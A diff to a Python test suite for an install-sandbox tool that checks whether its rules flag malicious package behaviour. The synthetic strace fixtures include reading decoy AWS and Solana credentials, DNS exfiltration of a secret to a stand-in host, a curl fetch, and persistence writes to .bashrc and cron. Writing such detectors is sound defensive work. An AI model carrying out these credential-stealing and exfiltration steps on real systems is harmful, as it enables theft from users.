@@ -95,6 +95,15 @@ class TraceTests(unittest.TestCase):
         self.assertEqual(sandbox.dns_name(packet), "exfil.example.invalid")
         self.assertIsNone(sandbox.dns_name(b"GET / HTTP/1.1\r\n"))
 
+    def test_package_of_and_added_lines(self):
+        self.assertEqual(sandbox.package_of("/work/node_modules/bcrypt"), "bcrypt")
+        self.assertEqual(sandbox.package_of("/work/node_modules/@scope/pkg/lib"), "@scope/pkg")
+        self.assertEqual(sandbox.package_of("/work/node_modules/a/node_modules/b"), "b")
+        self.assertIsNone(sandbox.package_of("/work"))
+        self.assertEqual(sandbox.added_lines("a\nb\nc\nd\ne\n", "a\n"), ", adding: `b` | `c` | `d` (+1 more)")
+        self.assertEqual(sandbox.added_lines("a\n\x1b[31mred\n", "a\n"), ", adding: `red`")
+        self.assertEqual(sandbox.added_lines("a\n", "a\n"), "")
+
     def test_safe_text(self):
         self.assertEqual(sandbox.safe_text("ok\x1b[31mred\x1b[0m \x1b]0;title\x07end\rX\x9b"), "okred endX")
 
@@ -117,30 +126,42 @@ class TraceTests(unittest.TestCase):
                 'connect(25, {sa_family=AF_INET, sin_port=htons(443), sin_addr=inet_addr("203.0.113.9")}, 16) = -1 ENETUNREACH (Network is unreachable)',
                 'connect(26, {sa_family=AF_INET, sin_port=htons(53), sin_addr=inet_addr("127.0.0.1")}, 16) = 0',
                 'sendto(26, "\\26\\336\\1\\0\\0\\1\\0\\0\\0\\0\\0\\0\\024{}\\5exfil\\7example\\7invalid\\0\\0\\1\\0\\1", 59, MSG_NOSIGNAL, NULL, 0) = 59'.format(secret[:20]),
+                'openat(AT_FDCWD, "/tmp/payload", O_WRONLY|O_CREAT|O_TRUNC|O_CLOEXEC, 0666) = 27',
                 'chmod("/tmp/payload", 0755) = 0',
+                'chmod("/tmp/pip-build-1/demo.dist-info", 0755) = 0',
                 'clone(child_stack=NULL, flags=SIGCHLD) = 12',
+                'clone(child_stack=NULL, flags=SIGCHLD) = 13',
             ]) + "\n")
             # The child runs node until it execs curl.
             write(out / "t.12", "\n".join([
                 'openat(AT_FDCWD, "/home/try/.config/solana/id.json", O_RDONLY) = 3',
                 'execve("/usr/bin/curl", ["curl", "-s", "https://example.invalid/x"], 0x1 /* 9 vars */) = 0',
             ]) + "\n")
+            # A dependency's install script runs in its own folder.
+            write(out / "t.13", "\n".join([
+                'chdir("/work/node_modules/@demo/native") = 0',
+                'execve("/usr/local/bin/node", ["node", "install.js"], 0x1 /* 9 vars */) = 0',
+                'sendto(3, "\\1\\2\\1\\0\\0\\1\\0\\0\\0\\0\\0\\0\\6github\\3com\\0\\0\\1\\0\\1", 28, MSG_NOSIGNAL, NULL, 0) = 28',
+            ]) + "\n")
             events = sandbox.read_trace(out)
-        found, summary = sandbox.analyze(events, planted, ["C /home/try", "C /home/try/.bashrc", "A /home/try/.zshrc", "A /out/t.10", "C /etc/resolv.conf", "A /etc/cron.d/x"])
+        files = {".bashrc": ("# skel\nexport PATH=$PATH:/x\necho hi\n", "# skel\n")}
+        found, summary = sandbox.analyze(events, planted, ["C /home/try", "C /home/try/.bashrc", "A /home/try/.zshrc", "A /out/t.10", "C /etc/resolv.conf", "A /etc/cron.d/x"], files)
         messages = {(item.rule_id, item.message) for item in found}
         self.assertIn(("TRY001", "`node collect.js` read the decoy AWS credentials (~/.aws/credentials)."), messages)
         self.assertIn(("TRY001", "`node collect.js` read the decoy Solana wallet key (~/.config/solana/id.json)."), messages)  # inherited by the child
         self.assertIn(("TRY002", "The decoy AWS credentials appeared in network traffic sent by `node collect.js`."), messages)
-        self.assertIn(("TRY003", "The install tried to connect to 203.0.113.9:443 while the network was off."), messages)
-        self.assertIn(("TRY003", "The install tried to look up {}.exfil.example.invalid while the network was off.".format(secret[:20])), messages)
+        self.assertIn(("TRY003", "The install tried to connect to 203.0.113.9:443 while the network was off (from the project's own scripts)."), messages)
+        self.assertIn(("TRY003", "The install tried to look up {}.exfil.example.invalid while the network was off (from the project's own scripts).".format(secret[:20])), messages)
+        self.assertIn(("TRY003", "The install tried to look up github.com while the network was off (from the install script of @demo/native)."), messages)
         self.assertIn(("TRY004", "The install ran curl: `curl -s https://example.invalid/x`."), messages)
-        self.assertIn(("TRY005", "`node collect.js` wrote ~/.bashrc."), messages)
+        self.assertIn(("TRY005", "`node collect.js` wrote ~/.bashrc, adding: `export PATH=$PATH:/x` | `echo hi`."), messages)
         self.assertIn(("TRY005", "The install changed ~/.zshrc."), messages)
         self.assertIn(("TRY005", "The install changed /etc/cron.d/x."), messages)
         self.assertIn(("TRY006", "`node collect.js` listed ~/.ssh."), messages)
         self.assertIn(("TRY007", "`node collect.js` made /tmp/payload executable."), messages)
         self.assertEqual(sum(1 for rule, message in messages if "bashrc" in message), 1)  # trace and diff report it once
-        self.assertFalse(any("missing" in message or ".npm" in message or "resolv.conf" in message for _rule, message in messages))
+        self.assertFalse(any("missing" in message or ".npm" in message or "resolv.conf" in message or "dist-info" in message for _rule, message in messages))
+        self.assertEqual(summary["network_by_package"]["github.com"], ["@demo/native"])
         self.assertEqual(summary["addresses"], ["203.0.113.9:443"])
         self.assertEqual(sandbox.verdict(found), "danger")
 
